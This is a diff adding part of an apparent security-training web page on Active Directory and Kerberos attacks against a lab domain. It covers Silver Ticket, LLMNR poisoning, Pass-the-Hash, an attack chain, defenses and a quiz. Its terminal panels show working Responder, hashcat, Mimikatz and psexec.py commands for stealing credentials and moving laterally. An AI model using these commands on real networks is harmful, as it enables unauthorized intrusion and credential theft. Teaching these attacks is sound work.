+          <div class="step-body"><div class="step-title">Forge Service Ticket (TGS)</div><div class="step-desc">Using Mimikatz kerberos::silver or ticketer.py, create a forged TGS for the target service claiming to be any user.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(139,92,246,0.12);border:2px solid var(--purple);color:var(--purple)">3</div>
+          <div class="step-body"><div class="step-title">Present Ticket Directly to Service</div><div class="step-desc">Inject and present the forged TGS directly to SQL01. No KDC contact. DC never sees this authentication.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(16,185,129,0.12);border:2px solid var(--green);color:var(--green)">4</div>
+          <div class="step-body"><div class="step-title">Service Trusts the Ticket</div><div class="step-desc">The service validates the ticket using the service account's key. It appears valid — access is granted. No DC logs generated.</div></div>
+        </div>
+      </div>
+    </div>
+    <div>
+      <div style="background:var(--bg2);border:1px solid var(--border);border-radius:12px;padding:24px;margin-bottom:16px">
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:16px">GOLDEN vs SILVER TICKET</div>
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:16px">
+          <div>
+            <div style="font-size:12px;color:var(--amber);font-family:'Sora',sans-serif;font-weight:700;margin-bottom:8px">👑 Golden Ticket</div>
+            <div style="font-size:12px;color:var(--muted);line-height:1.8">Forges TGT<br>Needs KRBTGT hash<br>Access any service<br>DC interaction<br>Detectable in DC logs</div>
+          </div>
+          <div>
+            <div style="font-size:12px;color:var(--purple);font-family:'Sora',sans-serif;font-weight:700;margin-bottom:8px">🌑 Silver Ticket</div>
+            <div style="font-size:12px;color:var(--muted);line-height:1.8">Forges TGS<br>Needs service account hash<br>Access specific service<br>No DC interaction<br>Stealthy — evades DC logging</div>
+          </div>
+        </div>
+      </div>
+      <div class="terminal">
+        <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">Silver Ticket — ticketer.py</span></div>
+        <div class="terminal-body">
+          <span class="t-comment"># Forge Silver Ticket for MSSQL service</span><br>
+          <span class="t-prompt">$</span> <span class="t-cmd">ticketer.py</span> <span class="t-flag">-nthash</span> <span class="t-arg">sqlservice_hash</span> <span class="t-flag">-domain-sid</span> <span class="t-arg">S-1-5-21-3847...</span> <span class="t-flag">-domain</span> <span class="t-arg">hackverse.local</span> <span class="t-flag">-spn</span> <span class="t-arg">MSSQLSvc/sql01.hackverse.local:1433</span> <span class="t-arg">Administrator</span><br><br>
+          <span class="t-output"><span class="t-success">Saving ticket in Administrator.ccache</span><br>[+] Silver Ticket for SQL01 generated<br>[+] No DC interaction — stealthy access granted</span>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 14: LLMNR POISONING ░░░░░ -->
+<section class="section fade-in" id="llmnr">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 14 — Network Credential Capture</div>
+    <h2 class="section-title">LLMNR Poisoning</h2>
+    <p class="section-desc">When DNS resolution fails, Windows broadcasts an LLMNR request on the local network. Attackers respond to these broadcasts, tricking victims into authenticating — and capturing NTLM hashes without exploiting any vulnerability.</p>
+  </div>
+
+  <div class="important-msg">
+    <div class="important-msg-icon">📡</div>
+    <div class="important-msg-text">"Attackers capture credentials without exploiting any vulnerability. They simply answer a network question."</div>
+  </div>
+
+  <div class="grid-2 mt-32" style="margin-top:32px">
+    <div>
+      <div class="step-flow">
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(6,182,212,0.12);border:2px solid var(--cyan);color:var(--cyan)">1</div>
+          <div class="step-body"><div class="step-title">Victim DNS Failure</div><div class="step-desc">User on HR-PC01 types \\fileshare (wrong name — real server is \\fileserver). DNS query fails to resolve the name.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(6,182,212,0.12);border:2px solid var(--cyan);color:var(--cyan)">2</div>
+          <div class="step-body"><div class="step-title">LLMNR Broadcast Sent</div><div class="step-desc">Windows falls back to LLMNR: broadcasts "Who has \\fileshare?" to the entire local network segment. All machines receive this.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">3</div>
+          <div class="step-body"><div class="step-title">Attacker (Responder) Responds</div><div class="step-desc">Attacker running Responder replies "I am \\fileshare!" The victim believes this rogue response and initiates authentication.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(239,68,68,0.15);border:2px solid var(--red);color:var(--red)">4</div>
+          <div class="step-body"><div class="step-title">NTLM Hash Captured</div><div class="step-desc">Victim's Windows automatically sends NTLMv2 authentication to the attacker. Responder logs the hash. No user interaction required.</div></div>
+        </div>
+      </div>
+    </div>
+    <div>
+      <div class="terminal">
+        <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">Responder — LLMNR Poisoning</span></div>
+        <div class="terminal-body">
+          <span class="t-comment"># Start Responder on network interface</span><br>
+          <span class="t-prompt">$</span> <span class="t-cmd">responder</span> <span class="t-flag">-I</span> <span class="t-arg">eth0</span> <span class="t-flag">-rdw</span><br><br>
+          <span class="t-output">[+] Listening for LLMNR / NBT-NS requests...<br>[+] Poisoning answers for all requests...<br><br>[LLMNR] Poisoned answer sent to 172.16.0.50<br>[SMB]  NTLMv2 captured!<br><br>User     : <span class="t-highlight">HACKVERSE\employee1</span><br>Hash     : <span class="t-success">employee1::HACKVERSE:abc123...NTLMv2</span></span><br><br>
+          <span class="t-comment"># Crack the captured hash</span><br>
+          <span class="t-prompt">$</span> <span class="t-cmd">hashcat</span> <span class="t-flag">-m</span> <span class="t-arg">5600</span> <span class="t-arg">ntlmv2.hash</span> <span class="t-arg">rockyou.txt</span>
+        </div>
+      </div>
+      <div class="card mt-16">
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--cyan);margin-bottom:8px">PROTOCOLS ABUSED BY RESPONDER</div>
+        <div style="font-size:13px;color:var(--muted);line-height:2">✦ LLMNR (Link-Local Multicast Name Resolution)<br>✦ NBT-NS (NetBIOS Name Service)<br>✦ mDNS (Multicast DNS)<br>✦ All capture NTLMv2 challenge/response</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 15: PASS-THE-HASH ░░░░░ -->
+<section class="section fade-in" id="pth">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 15 — NTLM Hash Abuse</div>
+    <h2 class="section-title">Pass-the-Hash</h2>
+    <p class="section-desc">Windows NTLM authentication uses password hashes directly. Attackers who steal an NTLM hash can authenticate to remote systems without ever knowing the plaintext password.</p>
+  </div>
+
+  <div class="important-msg">
+    <div class="important-msg-icon">🔐</div>
+    <div class="important-msg-text">"Authentication succeeds without the plaintext password. Windows accepts the hash directly."</div>
+  </div>
+
+  <div class="grid-2 mt-32" style="margin-top:32px">
+    <div class="step-flow">
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">1</div>
+        <div class="step-body"><div class="step-title">Compromise Victim Machine</div><div class="step-desc">Attacker gains access to HR-PC01 via exploitation, phishing, or LLMNR poisoning. Needs SYSTEM or admin privileges.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">2</div>
+        <div class="step-body"><div class="step-title">Extract NTLM Hash from LSASS</div><div class="step-desc">Mimikatz sekurlsa::logonpasswords dumps NTLM hashes from LSASS memory. The administrator hash is the target.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(245,158,11,0.12);border:2px solid var(--amber);color:var(--amber)">3</div>
+        <div class="step-body"><div class="step-title">Use Hash for Remote Auth</div><div class="step-desc">Tools like psexec.py, CrackMapExec, or wmiexec.py accept NTLM hashes directly in the -hashes flag. No password cracking needed.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(16,185,129,0.12);border:2px solid var(--green);color:var(--green)">4</div>
+        <div class="step-body"><div class="step-title">Access Granted</div><div class="step-desc">Target system (DC01, SQL01) grants access. Windows NTLM never checks if you know the password — only if the hash matches.</div></div>
+      </div>
+    </div>
+    <div>
+      <div class="terminal">
+        <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">Pass-the-Hash — psexec.py</span></div>
+        <div class="terminal-body">
+          <span class="t-comment"># Extract hash first</span><br>
+          <span class="t-prompt">mimikatz #</span> <span class="t-cmd">sekurlsa::logonpasswords</span><br>
+          <span class="t-output">Username: <span class="t-highlight">administrator</span><br>NTLM    : <span class="t-success">aad3b435b51404ee:5a4b8c7d9e2f1...</span></span><br><br>
+          <span class="t-comment"># Use hash to authenticate (no password needed)</span><br>
+          <span class="t-prompt">$</span> <span class="t-cmd">psexec.py</span> <span class="t-arg">administrator@172.16.0.10</span> <span class="t-flag">-hashes</span> <span class="t-arg">aad3b435b51404ee:5a4b8c7d9e2f1...</span><br><br>
+          <span class="t-output"><span class="t-success">Impacket v0.10.0</span><br>[+] Connected to DC01.hackverse.local<br>[+] Authenticated as administrator<br>C:\Windows\system32></span>
+        </div>
+      </div>
+      <div style="background:var(--bg2);border:1px solid var(--border);border-radius:10px;padding:20px;margin-top:16px">
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:12px">PtH vs PtT — KEY DIFFERENCE</div>
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;font-size:12px">
+          <div style="color:var(--muted)"><span style="color:var(--amber)">Pass-the-Hash</span><br>Uses NTLM hash<br>NTLM protocol<br>No ticket involved</div>
+          <div style="color:var(--muted)"><span style="color:var(--purple)">Pass-the-Ticket</span><br>Uses Kerberos ticket<br>Kerberos protocol<br>No hash needed</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 16: MATRIX ░░░░░ -->
+<section class="section fade-in" id="matrix">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 16</div>
+    <h2 class="section-title">Attack Comparison Matrix</h2>
+    <p class="section-desc">A comprehensive comparison of all Kerberos and AD attacks covered in this module. Use this as a reference during assessment and penetration testing.</p>
+  </div>
+
+  <div style="overflow-x:auto">
+    <table class="matrix-table">
+      <thead>
+        <tr>
+          <th>Attack</th>
+          <th>Target</th>
+          <th>Kerberos Phase</th>
+          <th>Creds Needed</th>
+          <th>Uses Tickets</th>
+          <th>Goal</th>
+          <th>Impact</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td><div class="attack-name-cell">AS-REP Roasting</div></td>
+          <td>Users w/ no pre-auth</td>
+          <td><span class="phase-badge phase-auth">AS-REQ/AS-REP</span></td>
+          <td><span class="matrix-badge badge-no">None</span></td>
+          <td><span class="matrix-badge badge-no">No</span></td>
+          <td>Offline password crack</td>
+          <td><span class="matrix-badge badge-partial">Medium</span></td>
+        </tr>
+        <tr>
+          <td><div class="attack-name-cell">Kerberoasting</div></td>
+          <td>Service accounts (SPN)</td>
+          <td><span class="phase-badge phase-tgs">TGS-REQ/TGS-REP</span></td>
+          <td><span class="matrix-badge badge-partial">Domain User</span></td>
+          <td><span class="matrix-badge badge-yes">Yes (TGS)</span></td>
+          <td>Crack service account password</td>
+          <td><span class="matrix-badge" style="background:rgba(239,68,68,0.12);color:var(--red);border:1px solid rgba(239,68,68,0.25)">High</span></td>
+        </tr>
+        <tr>
+          <td><div class="attack-name-cell">Pass-the-Ticket</div></td>
+          <td>LSASS ticket cache</td>
+          <td><span class="phase-badge phase-cache">Ticket Cache</span></td>
+          <td><span class="matrix-badge badge-partial">Local Admin</span></td>
+          <td><span class="matrix-badge badge-yes">Yes (stolen)</span></td>
+          <td>Lateral movement, impersonation</td>
+          <td><span class="matrix-badge" style="background:rgba(239,68,68,0.12);color:var(--red);border:1px solid rgba(239,68,68,0.25)">High</span></td>
+        </tr>
+        <tr>
+          <td><div class="attack-name-cell">Golden Ticket</div></td>
+          <td>KRBTGT account</td>
+          <td><span class="phase-badge phase-forge">Ticket Forgery</span></td>
+          <td><span class="matrix-badge" style="background:rgba(239,68,68,0.12);color:var(--red);border:1px solid rgba(239,68,68,0.25)">Domain Admin</span></td>
+          <td><span class="matrix-badge badge-yes">Yes (forged TGT)</span></td>
+          <td>Full domain persistence</td>
+          <td><span class="matrix-badge" style="background:rgba(239,68,68,0.2);color:var(--red);border:1px solid rgba(239,68,68,0.4);font-weight:700">⚠ CRITICAL</span></td>
+        </tr>
+        <tr>
+          <td><div class="attack-name-cell">Silver Ticket</div></td>
+          <td>Service accounts</td>
+          <td><span class="phase-badge phase-forge">Ticket Forgery</span></td>
+          <td><span class="matrix-badge badge-partial">Svc Acct Hash</span></td>
+          <td><span class="matrix-badge badge-yes">Yes (forged TGS)</span></td>
+          <td>Stealthy service access</td>
+          <td><span class="matrix-badge" style="background:rgba(239,68,68,0.12);color:var(--red);border:1px solid rgba(239,68,68,0.25)">High</span></td>
+        </tr>
+        <tr>
+          <td><div class="attack-name-cell">LLMNR Poisoning</div></td>
+          <td>DNS failure broadcasts</td>
+          <td><span class="phase-badge phase-ntlm">Network/NTLM</span></td>
+          <td><span class="matrix-badge badge-no">None</span></td>
+          <td><span class="matrix-badge badge-no">No</span></td>
+          <td>Capture NTLMv2 hashes</td>
+          <td><span class="matrix-badge badge-partial">Medium-High</span></td>
+        </tr>
+        <tr>
+          <td><div class="attack-name-cell">Pass-the-Hash</div></td>
+          <td>NTLM hash (LSASS)</td>
+          <td><span class="phase-badge phase-ntlm">NTLM Auth</span></td>
+          <td><span class="matrix-badge badge-partial">NTLM Hash</span></td>
+          <td><span class="matrix-badge badge-no">No</span></td>
+          <td>Remote auth without password</td>
+          <td><span class="matrix-badge" style="background:rgba(239,68,68,0.12);color:var(--red);border:1px solid rgba(239,68,68,0.25)">High</span></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 17: FULL AD ATTACK CHAIN ░░░░░ -->
+<section class="section fade-in" id="fullchain">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 17</div>
+    <h2 class="section-title">Full AD Attack Chain</h2>
+    <p class="section-desc">How a real-world attack on hackverse.local unfolds — from the first network packet to complete domain dominance. Every technique connects to the next.</p>
+  </div>
+
+  <div class="ad-chain">
+    <div class="ad-chain-step">
+      <div class="ad-chain-left">
+        <div class="ad-chain-icon" style="background:rgba(6,182,212,0.1);border-color:var(--cyan);color:var(--cyan)">📡</div>
+        <div class="ad-chain-line" style="background:linear-gradient(to bottom,var(--cyan),var(--green))"></div>
+      </div>
+      <div class="ad-chain-body">
+        <div class="ad-chain-title">LLMNR Poisoning</div>
+        <div class="ad-chain-sub">User on HR-PC01 mistype → LLMNR broadcast → Responder captures NTLMv2 hash</div>
+        <span class="ad-chain-impact" style="background:rgba(6,182,212,0.1);color:var(--cyan);border:1px solid rgba(6,182,212,0.2)">📡 Initial credential capture</span>
+      </div>
+    </div>
+    <div class="ad-chain-step">
+      <div class="ad-chain-left">
+        <div class="ad-chain-icon" style="background:rgba(16,185,129,0.1);border-color:var(--green);color:var(--green)">🔑</div>
+        <div class="ad-chain-line" style="background:linear-gradient(to bottom,var(--green),var(--amber))"></div>
+      </div>
+      <div class="ad-chain-body">
+        <div class="ad-chain-title">Pass-the-Hash → Initial Access</div>
+        <div class="ad-chain-sub">Captured NTLM hash used with psexec.py → Remote shell on HR-PC01 as employee1</div>
+        <span class="ad-chain-impact" style="background:rgba(16,185,129,0.1);color:var(--green);border:1px solid rgba(16,185,129,0.2)">✦ Foothold established</span>
+      </div>
+    </div>
+    <div class="ad-chain-step">
+      <div class="ad-chain-left">
+        <div class="ad-chain-icon" style="background:rgba(245,158,11,0.1);border-color:var(--amber);color:var(--amber)">🔎</div>
+        <div class="ad-chain-line" style="background:linear-gradient(to bottom,var(--amber),var(--amber))"></div>
+      </div>
+      <div class="ad-chain-body">
+        <div class="ad-chain-title">Kerberos Enumeration</div>
+        <div class="ad-chain-sub">GetUserSPNs.py reveals sqlservice, backupsvc SPNs. GetNPUsers.py finds employee2 with no pre-auth.</div>
+        <span class="ad-chain-impact" style="background:rgba(245,158,11,0.1);color:var(--amber);border:1px solid rgba(245,158,11,0.2)">🔍 Attack targets identified</span>
+      </div>
+    </div>
+    <div class="ad-chain-step">
+      <div class="ad-chain-left">
+        <div class="ad-chain-icon" style="background:rgba(245,158,11,0.1);border-color:var(--amber);color:var(--amber)">⚙️</div>
+        <div class="ad-chain-line" style="background:linear-gradient(to bottom,var(--amber),var(--purple))"></div>
+      </div>
+      <div class="ad-chain-body">
+        <div class="ad-chain-title">Kerberoasting → Service Account</div>
+        <div class="ad-chain-sub">TGS requested for MSSQLSvc SPN. sqlservice hash cracked offline → Sql@dmin2023! recovered</div>
+        <span class="ad-chain-impact" style="background:rgba(245,158,11,0.1);color:var(--amber);border:1px solid rgba(245,158,11,0.2)">🎯 SQL Server admin access</span>
+      </div>
+    </div>
+    <div class="ad-chain-step">
+      <div class="ad-chain-left">
+        <div class="ad-chain-icon" style="background:rgba(139,92,246,0.1);border-color:var(--purple);color:var(--purple)">🎟️</div>
+        <div class="ad-chain-line" style="background:linear-gradient(to bottom,var(--purple),var(--red))"></div>
+      </div>
+      <div class="ad-chain-body">
+        <div class="ad-chain-title">Pass-the-Ticket → Lateral Movement</div>
+        <div class="ad-chain-sub">Mimikatz extracts administrator TGT from SQL01 LSASS. Ticket injected → access to DC01</div>
+        <span class="ad-chain-impact" style="background:rgba(139,92,246,0.1);color:var(--purple);border:1px solid rgba(139,92,246,0.2)">↗ Elevated to Domain Admin</span>
+      </div>
+    </div>
+    <div class="ad-chain-step">
+      <div class="ad-chain-left">
+        <div class="ad-chain-icon" style="background:rgba(239,68,68,0.1);border-color:var(--red);color:var(--red)">👑</div>
+        <div class="ad-chain-line" style="background:linear-gradient(to bottom,var(--red),var(--red))"></div>
+      </div>
+      <div class="ad-chain-body">
+        <div class="ad-chain-title">Golden Ticket → Full Persistence</div>
+        <div class="ad-chain-sub">DCSync extracts KRBTGT hash. Forged Golden TGT created. Attacker now has permanent, stealthy access as any user.</div>
+        <span class="ad-chain-impact" style="background:rgba(239,68,68,0.12);color:var(--red);border:1px solid rgba(239,68,68,0.25)">⚠ Domain fully compromised</span>
+      </div>
+    </div>
+    <div class="ad-chain-step">
+      <div class="ad-chain-left">
+        <div class="ad-chain-icon" style="background:rgba(239,68,68,0.2);border-color:var(--red);color:var(--red);font-size:12px">🌐</div>
+      </div>
+      <div class="ad-chain-body" style="padding-bottom:0">
+        <div class="ad-chain-title" style="color:var(--red)">Domain Dominance — hackverse.local OWNED</div>
+        <div class="ad-chain-sub">Every system, every account, every secret accessible. KRBTGT rotation is the only recovery path.</div>
+        <span class="ad-chain-impact" style="background:rgba(239,68,68,0.15);color:var(--red);border:1px solid rgba(239,68,68,0.3);font-weight:700">💀 COMPLETE ENTERPRISE COMPROMISE</span>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 18: DEFENSE ░░░░░ -->
+<section class="section fade-in" id="defense">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 18</div>
+    <h2 class="section-title">Detection & Mitigation</h2>
+    <p class="section-desc">Defensive controls to detect and prevent the attacks covered in this module. Each defense maps to the attacks it mitigates.</p>
+  </div>
+
+  <div class="defense-grid">
+    <div class="defense-card card-green">
+      <div class="defense-icon">🔒</div>
+      <div class="defense-title">Enforce Kerberos Pre-Authentication</div>
+      <div class="defense-desc">Ensure all accounts have "Do not require Kerberos preauthentication" disabled in AD. Review via Get-ADUser -Filter {DoesNotRequirePreAuth -eq $true}.</div>
+      <div class="defense-attacks">Prevents: AS-REP Roasting</div>
+    </div>
+    <div class="defense-card card-cyan">
+      <div class="defense-icon">🔄</div>
+      <div class="defense-title">Rotate Service Account Passwords</div>
+      <div class="defense-desc">Use gMSA (Group Managed Service Accounts) for automatic password rotation. Long, complex passwords (25+ chars) make Kerberoasting cracking infeasible.</div>
+      <div class="defense-attacks">Prevents: Kerberoasting, Silver Ticket</div>
+    </div>
+    <div class="defense-card card-amber">
+      <div class="defense-icon">🛡️</div>
+      <div class="defense-title">Protect LSASS Memory</div>
+      <div class="defense-desc">Enable Credential Guard, LSA Protection (RunAsPPL), and Restricted Admin Mode. These make LSASS memory inaccessible to most credential dumping tools.</div>
+      <div class="defense-attacks">Prevents: Pass-the-Ticket, Pass-the-Hash, Credential Dumping</div>
+    </div>
+    <div class="defense-card card-purple">
+      <div class="defense-icon">👑</div>
+      <div class="defense-title">Rotate KRBTGT Password Twice</div>
+      <div class="defense-desc">If Golden Ticket attack is suspected, rotate KRBTGT password twice within 10 hours. This invalidates all existing Golden Tickets. Plan for service disruption.</div>
+      <div class="defense-attacks">Prevents: Golden Ticket (post-incident)</div>
+    </div>
+    <div class="defense-card card-green">
+      <div class="defense-icon">📡</div>
+      <div class="defense-title">Disable LLMNR & NBT-NS</div>
+      <div class="defense-desc">Disable LLMNR via Group Policy: Computer Config → Admin Templates → Network → DNS Client → Turn Off Multicast Name Resolution. Also disable NBT-NS in adapter settings.</div>
+      <div class="defense-attacks">Prevents: LLMNR Poisoning</div>
+    </div>
+    <div class="defense-card card-cyan">
+      <div class="defense-icon">📊</div>
+      <div class="defense-title">Monitor Kerberos Event Logs</div>
+      <div class="defense-desc">Monitor Event IDs: 4768 (TGT request), 4769 (TGS request with RC4 encryption — Kerberoasting indicator), 4771 (pre-auth failure). Alert on anomalous patterns.</div>
+      <div class="defense-attacks">Detects: Kerberoasting, AS-REP Roasting, Golden Ticket</div>
+    </div>
+    <div class="defense-card card-amber">
+      <div class="defense-icon">🔐</div>
+      <div class="defense-title">Implement Least Privilege</div>
+      <div class="defense-desc">Service accounts should only have permissions needed for their service. Avoid adding service accounts to Domain Admins. Use tiered administration model.</div>
+      <div class="defense-attacks">Limits impact of: All ticket attacks</div>
+    </div>
+    <div class="defense-card card-purple">
+      <div class="defense-icon">🕵️</div>
+      <div class="defense-title">Deploy Honeypot SPNs</div>
+      <div class="defense-desc">Create fake high-value service accounts with SPNs and alert on any TGS request for them. Any request for a honeypot SPN indicates Kerberoasting activity.</div>
+      <div class="defense-attacks">Detects: Kerberoasting enumeration</div>
+    </div>
+  </div>
+
+  <div style="margin-top:32px">
+    <div class="wireshark">
+      <div class="wireshark-bar"><span class="wireshark-title">🦈 Wireshark — Kerberos Attack Traffic Detection</span></div>
+      <div class="ws-header-row"><div class="ws-col">No.</div><div class="ws-col">Source</div><div class="ws-col">Dest</div><div class="ws-col">Protocol</div><div class="ws-col">Info</div></div>
+      <div class="wireshark-packets">
+        <div class="ws-row kerberos"><div class="ws-col">1</div><div class="ws-col">172.16.0.50</div><div class="ws-col">172.16.0.10</div><div class="ws-col kerberos-text">KRB5</div><div class="ws-col info">AS-REQ — employee1@HACKVERSE.LOCAL (normal)</div></div>
+        <div class="ws-row attack"><div class="ws-col">2</div><div class="ws-col">172.16.0.99</div><div class="ws-col">172.16.0.10</div><div class="ws-col attack-text">KRB5</div><div class="ws-col" style="color:var(--red)">⚠ AS-REQ without pre-auth (ATTACKER — AS-REP Roasting!)</div></div>
+        <div class="ws-row kerberos"><div class="ws-col">3</div><div class="ws-col">172.16.0.50</div><div class="ws-col">172.16.0.10</div><div class="ws-col kerberos-text">KRB5</div><div class="ws-col info">TGS-REQ — MSSQLSvc/sql01 (normal)</div></div>
+        <div class="ws-row attack"><div class="ws-col">4</div><div class="ws-col">172.16.0.99</div><div class="ws-col">172.16.0.10</div><div class="ws-col attack-text">KRB5</div><div class="ws-col" style="color:var(--red)">⚠ TGS-REQ RC4 encryption — ALL SPNs requested (Kerberoasting!)</div></div>
+        <div class="ws-row attack"><div class="ws-col">5</div><div class="ws-col">172.16.0.99</div><div class="ws-col">172.16.0.20</div><div class="ws-col attack-text">KRB5</div><div class="ws-col" style="color:var(--red)">⚠ TGS presented — no prior TGT exchange seen (Pass-the-Ticket!)</div></div>
+        <div class="ws-row"><div class="ws-col">6</div><div class="ws-col">172.16.0.50</div><div class="ws-col">172.16.0.255</div><div class="ws-col" style="color:var(--amber)">LLMNR</div><div class="ws-col" style="color:var(--amber)">⚠ Name query — "fileshare" (LLMNR broadcast — poisoning possible)</div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 19: ASSESSMENT ░░░░░ -->
+<section class="section fade-in" id="assessment">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 19</div>
+    <h2 class="section-title">Interactive Assessment</h2>
+    <p class="section-desc">Test your understanding of the Kerberos attack chain. Click an answer to reveal the explanation.</p>
+  </div>
+
+  <div class="quiz-grid">
+    <div class="quiz-card">
+      <div class="quiz-num">QUESTION 01</div>
+      <div class="quiz-q">Which Kerberos phase does AS-REP Roasting exploit?</div>
+      <div class="quiz-options">
+        <div class="quiz-opt" onclick="answer(this,'wrong','AS-REP Roasting targets the authentication phase (AS-REQ/AS-REP), not the ticket granting phase.')">TGS-REQ / TGS-REP Phase</div>
+        <div class="quiz-opt" onclick="answer(this,'correct','Correct! AS-REP Roasting exploits the AS-REQ/AS-REP phase. When pre-authentication is disabled, the KDC returns an AS-REP with encrypted data without verifying identity.')">AS-REQ / AS-REP Phase ✓</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','LSASS ticket cache is targeted by Pass-the-Ticket, not AS-REP Roasting.')">LSASS Ticket Cache</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','Service ticket validation is abused by Silver Ticket attacks, not AS-REP Roasting.')">Service Ticket Validation</div>
+      </div>
+      <div class="quiz-result" id="qr-0"></div>
+    </div>
+
+    <div class="quiz-card">
+      <div class="quiz-num">QUESTION 02</div>
+      <div class="quiz-q">Why is the KRBTGT account so critical to domain security?</div>
+      <div class="quiz-options">
+        <div class="quiz-opt" onclick="answer(this,'wrong','KRBTGT is used for signing TGTs, not just for admin login.')">It is the default administrator account</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','KRBTGT does not manage DNS or network services.')">It manages DNS for the domain</div>
+        <div class="quiz-opt" onclick="answer(this,'correct','Correct! KRBTGT signs ALL TGTs in the domain. If its hash is stolen, attackers can forge unlimited Golden Tickets impersonating any user — including Domain Admin.')">Its hash signs every TGT — Golden Ticket enables full compromise ✓</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','KRBTGT is not the primary firewall account.')">It controls domain firewall rules</div>
+      </div>
+      <div class="quiz-result" id="qr-1"></div>
+    </div>
+
+    <div class="quiz-card">
+      <div class="quiz-num">QUESTION 03</div>
+      <div class="quiz-q">What process stores Kerberos tickets in Windows memory?</div>
+      <div class="quiz-options">
+        <div class="quiz-opt" onclick="answer(this,'wrong','svchost.exe hosts many services but does not store Kerberos tickets.')">svchost.exe</div>
+        <div class="quiz-opt" onclick="answer(this,'correct','Correct! LSASS (Local Security Authority Subsystem Service) handles authentication and stores Kerberos TGTs, service tickets, and session keys in memory.')">lsass.exe ✓</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','winlogon.exe manages login UI but delegates credential storage to LSASS.')">winlogon.exe</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','explorer.exe is the Windows shell and has nothing to do with Kerberos tickets.')">explorer.exe</div>
+      </div>
+      <div class="quiz-result" id="qr-2"></div>
+    </div>
+
+    <div class="quiz-card">
+      <div class="quiz-num">QUESTION 04</div>
+      <div class="quiz-q">Why is a Silver Ticket considered stealthier than a Golden Ticket?</div>
+      <div class="quiz-options">
+        <div class="quiz-opt" onclick="answer(this,'wrong','Silver Tickets still require the service account hash — just not the KRBTGT hash.')">Silver Tickets need no account hashes</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','Silver Tickets do leave some logs at the target service, but none at the DC.')">Silver Tickets leave no logs anywhere</div>
+        <div class="quiz-opt" onclick="answer(this,'correct','Correct! Silver Tickets bypass the Domain Controller entirely. The forged TGS goes directly to the target service, generating no DC-level Kerberos logs, which makes detection much harder.')">Silver Tickets bypass the Domain Controller — no DC logging ✓</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','Silver Tickets actually target specific services — they are more limited than Golden Tickets in scope.')">Silver Tickets grant access to all domain services</div>
+      </div>
+      <div class="quiz-result" id="qr-3"></div>
+    </div>
+
+    <div class="quiz-card">
+      <div class="quiz-num">QUESTION 05</div>
+      <div class="quiz-q">What does Kerberoasting target?</div>
+      <div class="quiz-options">
+        <div class="quiz-opt" onclick="answer(this,'wrong','LLMNR broadcasts are targeted by LLMNR Poisoning, not Kerberoasting.')">LLMNR name resolution broadcasts</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','Accounts without pre-auth are targeted by AS-REP Roasting.')">Users without Kerberos pre-authentication</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','KRBTGT is targeted in Golden Ticket attacks, not Kerberoasting.')">The KRBTGT account hash</div>
+        <div class="quiz-opt" onclick="answer(this,'correct','Correct! Kerberoasting targets service accounts with SPNs. The TGS service ticket is encrypted with the service account password hash, which can be cracked offline.')">Service accounts with SPNs — crack TGS hash offline ✓</div>
+      </div>
+      <div class="quiz-result" id="qr-4"></div>
+    </div>
+
+    <div class="quiz-card">
+      <div class="quiz-num">QUESTION 06</div>
+      <div class="quiz-q">In the full AD attack chain, what typically comes after Pass-the-Ticket allows access to the Domain Controller?</div>
+      <div class="quiz-options">
+        <div class="quiz-opt" onclick="answer(this,'wrong','LLMNR Poisoning is an early-stage attack for credential capture, not a post-DC-access step.')">Launch LLMNR Poisoning</div>
